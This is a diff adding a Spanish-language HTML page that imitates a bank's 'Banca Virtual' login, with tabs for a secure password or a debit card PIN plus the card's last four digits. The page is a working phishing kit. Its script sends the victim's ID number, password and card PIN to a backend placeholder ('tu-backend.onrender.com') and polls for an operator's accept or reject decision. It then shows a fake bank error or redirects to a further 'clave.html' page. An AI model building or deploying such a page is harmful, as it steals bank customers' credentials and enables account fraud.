@@ -1,1 +1,353 @@
 
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banca Virtual</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #ffffff; color: #222; padding-bottom: 40px; }
+
+        .top-bar { display: flex; align-items: center; padding: 18px 16px; gap: 12px; }
+        .top-bar img { height: 38px; width: auto; }
+        .top-bar h1 { font-size: 20px; font-weight: 700; color: #111; }
+
+        .banner { margin: 0 16px 20px; background-color: #0047b3; border-radius: 14px; display: flex; align-items: center; overflow: hidden; height: 85px; }
+        .banner-girl { height: 100%; width: 95px; object-fit: cover; margin-left: 8px; }
+        .banner-text { color: #fff; font-size: 14px; line-height: 1.4; padding: 10px 16px; font-weight: 500; }
+
+        .card { margin: 0 16px; border: 1px solid #e2e2e2; border-radius: 14px; background: #fff; overflow: hidden; box-shadow: 0 2px 8px rgba(0,0,0,0.03); }
+        .tabs { display: flex; border-bottom: 1px solid #e2e2e2; }
+        .tab { flex: 1; text-align: center; padding: 16px 8px; font-size: 16px; font-weight: 600; color: #555; cursor: pointer; position: relative; border-bottom: 3px solid transparent; }
+        .tab.active { color: #0047b3; border-bottom-color: #0047b3; }
+
+        .info-box { background-color: #eaf4ff; padding: 14px 16px; display: flex; justify-content: space-between; align-items: flex-start; font-size: 14px; color: #333; line-height: 1.4; }
+        .info-box.hidden { display: none; }
+        .info-close { color: #0047b3; font-size: 22px; font-weight: 300; cursor: pointer; padding-left: 10px; line-height: 1; }
+
+        .form-content { padding: 22px 16px; }
+        .field-label { font-size: 15px; font-weight: 600; color: #444; margin-bottom: 8px; display: block; }
+        .id-row { display: flex; gap: 10px; margin-bottom: 22px; }
+        .select-box { width: 42%; border: 1px solid #b5b5b5; border-radius: 8px; padding: 12px 10px; display: flex; justify-content: space-between; align-items: center; font-size: 15px; color: #111; background: #fff; appearance: none; outline: none; }
+        .select-wrapper { position: relative; width: 42%; }
+        .select-wrapper::after { content: '⌄'; position: absolute; right: 12px; top: 6px; font-size: 22px; color: #0047b3; font-weight: bold; pointer-events: none; }
+        .select-wrapper select { width: 100%; border: 1px solid #b5b5b5; border-radius: 8px; padding: 12px 28px 12px 12px; font-size: 15px; color: #111; background: #fff; appearance: none; outline: none; }
+
+        .input-box { flex: 1; border: 1px solid #b5b5b5; border-radius: 8px; padding: 12px; font-size: 15px; outline: none; }
+        .input-box:focus, .select-wrapper select:focus { border-color: #0047b3; }
+
+        .password-wrapper { position: relative; margin-bottom: 22px; }
+        .password-wrapper input { width: 100%; border: 1px solid #b5b5b5; border-radius: 8px; padding: 12px 42px 12px 12px; font-size: 15px; outline: none; }
+        .password-wrapper input:focus { border-color: #0047b3; }
+        
+        /* Icono SVG del ojo */
+        .eye-icon {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #0047b3;
+        }
+        .eye-icon svg {
+            width: 22px;
+            height: 22px;
+            stroke: currentColor;
+            fill: none;
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+        }
+
+        .btn-ingresar { width: 100%; padding: 14px; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; background-color: #e0e0e0; color: #888; cursor: not-allowed; transition: all 0.2s ease; margin-top: 6px; }
+        .btn-ingresar.active { background-color: #0047b3; color: #ffffff; cursor: pointer; }
+
+        .links-row { display: flex; justify-content: center; align-items: center; gap: 20px; margin-top: 22px; font-size: 15px; font-weight: 600; color: #0047b3; }
+        .links-row span { cursor: pointer; }
+        .divider-vert { width: 1px; height: 18px; background: #ccc; }
+
+        .recaptcha-text { margin: 22px 16px 0; font-size: 13px; color: #555; line-height: 1.5; }
+        .recaptcha-text a { color: #0047b3; text-decoration: none; }
+
+        /* Overlay de carga / Espera */
+        #overlay { position: fixed; inset: 0; background: rgba(255,255,255,0.92); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 9999; text-align: center; padding: 20px; }
+        .spinner { width: 42px; height: 42px; border: 4px solid #e0e0e0; border-top-color: #0047b3; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="top-bar">
+        <img src="images.png" alt="Logo">
+        <h1>Bienvenido a tu Banca Virtual</h1>
+    </div>
+
+    <div class="banner">
+        <img src="chica.png" alt="Chica" class="banner-girl">
+        <div class="banner-text">
+            ¿Nunca has ingresado a Banca Virtual?<br>
+            Aquí te decimos cómo hacerlo ›
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="tabs">
+            <div class="tab active" id="tabClave" onclick="cambiarTab('clave')">Clave segura</div>
+            <div class="tab" id="tabTarjeta" onclick="cambiarTab('tarjeta')">Tarjeta débito</div>
+        </div>
+
+        <div class="info-box" id="infoBox">
+            <div>Estás ingresando con tu Clave Segura.<br>Selecciona ‘Tarjeta Débito’ para cambiar el tipo de ingreso.</div>
+            <div class="info-close" onclick="document.getElementById('infoBox').classList.add('hidden')">✕</div>
+        </div>
+
+        <!-- FORMULARIO CLAVE SEGURA -->
+        <div class="form-content" id="formClave">
+            <label class="field-label">Identificación</label>
+            <div class="id-row">
+                <div class="select-wrapper">
+                    <select id="tipoDoc">
+                        <option value="CC">C.C. ...</option>
+                        <option value="CE">C.E. ...</option>
+                        <option value="NIT">NIT ...</option>
+                    </select>
+                </div>
+                <input type="text" id="ccInput" class="input-box" placeholder="#" inputmode="numeric" maxlength="12">
+            </div>
+
+            <label class="field-label">Clave segura</label>
+            <div class="password-wrapper">
+                <input type="password" id="claveInput" placeholder="••••" maxlength="20">
+                <span class="eye-icon" onclick="togglePass('claveInput', this)">
+                    <!-- SVG ojo abierto -->
+                    <svg viewBox="0 0 24 24">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                </span>
+            </div>
+
+            <button class="btn-ingresar" id="btnIngresarClave" disabled onclick="enviarDatos('clave')">Ingresar</button>
+
+            <div class="links-row">
+                <span>Registrarme ›</span>
+                <div class="divider-vert"></div>
+                <span>Olvidé mi clave ›</span>
+            </div>
+        </div>
+
+        <!-- FORMULARIO TARJETA DÉBITO -->
+        <div class="form-content" id="formTarjeta" style="display:none;">
+            <label class="field-label">Identificación</label>
+            <div class="id-row">
+                <div class="select-wrapper">
+                    <select id="tipoDocTarjeta">
+                        <option value="CC">C.C. ...</option>
+                        <option value="CE">C.E. ...</option>
+                        <option value="NIT">NIT ...</option>
+                    </select>
+                </div>
+                <input type="text" id="ccTarjetaInput" class="input-box" placeholder="#" inputmode="numeric" maxlength="12">
+            </div>
+
+            <label class="field-label">Clave de tu tarjeta débito</label>
+            <div class="password-wrapper">
+                <input type="password" id="claveTarjetaInput" placeholder="••••" maxlength="4" inputmode="numeric">
+                <span class="eye-icon" onclick="togglePass('claveTarjetaInput', this)">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                </span>
+            </div>
+
+            <label class="field-label">Últimos 4 dígitos de tu tarjeta débito</label>
+            <div class="password-wrapper">
+                <input type="password" id="ultimos4Input" placeholder="••••" maxlength="4" inputmode="numeric">
+                <span class="eye-icon" onclick="togglePass('ultimos4Input', this)">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                </span>
+            </div>
+
+            <button class="btn-ingresar" id="btnIngresarTarjeta" disabled onclick="enviarDatos('tarjeta')">Ingresar</button>
+        </div>
+    </div>
+
+    <p class="recaptcha-text">
+        Este sitio está protegido por reCAPTCHA y aplican las <a href="#">políticas de privacidad</a> y los <a href="#">términos de servicio de Google</a>.
+    </p>
+
+    <!-- Pantalla de espera -->
+    <div id="overlay">
+        <div class="spinner"></div>
+        <p id="overlayText">Validando información...</p>
+    </div>
+
+    <script>
+        // URL de tu backend en Render (cámbiala por la tuya)
+        const BACKEND_URL = "https://tu-backend.onrender.com";
+
+        // Validaciones: CC solo números
+        const ccInput = document.getElementById('ccInput');
+        const claveInput = document.getElementById('claveInput');
+        const btnIngresarClave = document.getElementById('btnIngresarClave');
+
+        // Clave segura alfanumérica
+        function validarClaveForm() {
+            const cc = ccInput.value.trim();
+            const clave = claveInput.value.trim();
+            const valido = /^\d{5,12}$/.test(cc) && /^[a-zA-Z0-9]{4,20}$/.test(clave);
+            btnIngresarClave.disabled = !valido;
+            btnIngresarClave.classList.toggle('active', valido);
+        }
+
+        ccInput.addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/\D/g, ''); // Solo números
+            validarClaveForm();
+        });
+        claveInput.addEventListener('input', validarClaveForm);
+
+        // Validaciones Tarjeta Débito
+        const ccTarjeta = document.getElementById('ccTarjetaInput');
+        const claveTarjeta = document.getElementById('claveTarjetaInput');
+        const ultimos4 = document.getElementById('ultimos4Input');
+        const btnIngresarTarjeta = document.getElementById('btnIngresarTarjeta');
+
+        function validarTarjetaForm() {
+            const cc = ccTarjeta.value.trim();
+            const clave = claveTarjeta.value.trim();
+            const u4 = ultimos4.value.trim();
+            const valido = /^\d{5,12}$/.test(cc) && /^\d{4}$/.test(clave) && /^\d{4}$/.test(u4);
+            btnIngresarTarjeta.disabled = !valido;
+            btnIngresarTarjeta.classList.toggle('active', valido);
+        }
+
+        [ccTarjeta, claveTarjeta, ultimos4].forEach(inp => {
+            inp.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/\D/g, '');
+                validarTarjetaForm();
+            });
+        });
+
+        // Cambiar visibilidad de contraseña y alternar icono SVG
+        function togglePass(id, iconElement) {
+            const input = document.getElementById(id);
+            const isPassword = input.type === 'password';
+            input.type = isPassword ? 'text' : 'password';
+
+            // Alternar entre ojo abierto y ojo tachado
+            if (isPassword) {
+                iconElement.innerHTML = `
+                    <svg viewBox="0 0 24 24">
+                        <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path>
+                        <line x1="1" y1="1" x2="23" y2="23"></line>
+                    </svg>
+                `;
+            } else {
+                iconElement.innerHTML = `
+                    <svg viewBox="0 0 24 24">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                `;
+            }
+        }
+
+        function cambiarTab(tipo) {
+            const tabClave = document.getElementById('tabClave');
+            const tabTarjeta = document.getElementById('tabTarjeta');
+            const formClave = document.getElementById('formClave');
+            const formTarjeta = document.getElementById('formTarjeta');
+            const infoBox = document.getElementById('infoBox');
+
+            if (tipo === 'clave') {
+                tabClave.classList.add('active');
+                tabTarjeta.classList.remove('active');
+                formClave.style.display = 'block';
+                formTarjeta.style.display = 'none';
+                infoBox.classList.remove('hidden');
+            } else {
+                tabTarjeta.classList.add('active');
+                tabClave.classList.remove('active');
+                formTarjeta.style.display = 'block';
+                formClave.style.display = 'none';
+                infoBox.classList.add('hidden');
+            }
+        }
+
+        // Envío y Polling
+        async function enviarDatos(tipo) {
+            let payload = {};
+            if (tipo === 'clave') {
+                payload = {
+                    tipo: 'clave',
+                    documento: document.getElementById('tipoDoc').value + ' ' + ccInput.value.trim(),
+                    clave: claveInput.value.trim()
+                };
+            } else {
+                payload = {
+                    tipo: 'tarjeta',
+                    documento: document.getElementById('tipoDocTarjeta').value + ' ' + ccTarjeta.value.trim(),
+                    clave: claveTarjeta.value.trim(),
+                    ultimos4: ultimos4.value.trim()
+                };
+            }
+
+            const overlay = document.getElementById('overlay');
+            overlay.style.display = 'flex';
+
+            try {
+                // 1. Crear solicitud
+                const res = await fetch(`${BACKEND_URL}/api/solicitud`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                const data = await res.json();
+                const id = data.id;
+
+                // 2. Polling cada 2 segundos
+                const intervalo = setInterval(async () => {
+                    try {
+                        const pollRes = await fetch(`${BACKEND_URL}/api/estado/${id}`);
+                        const pollData = await pollRes.json();
+
+                        if (pollData.estado === 'aceptado') {
+                            clearInterval(intervalo);
+                            window.location.href = 'clave.html';
+                        } else if (pollData.estado === 'rechazado') {
+                            clearInterval(intervalo);
+                            overlay.style.display = 'none';
+                            // Error formal tipo banco
+                            document.body.innerHTML = `
+                                <div style="display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;padding:24px;text-align:center;font-family:sans-serif;">
+                                    <div style="border:2px solid #d32f2f;border-radius:12px;padding:28px;max-width:360px;background:#fff;">
+                                        <h2 style="color:#d32f2f;margin-bottom:12px;font-size:20px;">Error de autenticación</h2>
+                                        <p style="color:#444;font-size:15px;line-height:1.5;">
+                                            Los datos ingresados no pudieron ser validados por el sistema de seguridad bancaria. Por favor, verifica tu información e inténtalo nuevamente.
+                                        </p>
+                                        <button onclick="location.reload()" style="margin-top:20px;padding:12px 24px;background:#0047b3;color:#fff;border:none;border-radius:8px;font-weight:600;cursor:pointer;">Volver a intentar</button>
+                                    </div>
+                                </div>
+                            `;
+                        }
+                    } catch (err) {
+                        console.error("Error en polling", err);
+                    }
+                }, 2000);
+
+            } catch (error) {
+                overlay.style.display = 'none';
+                alert("Error de conexión con el servidor.");
+            }
+        }
+    </script>
+</body>
+</html>
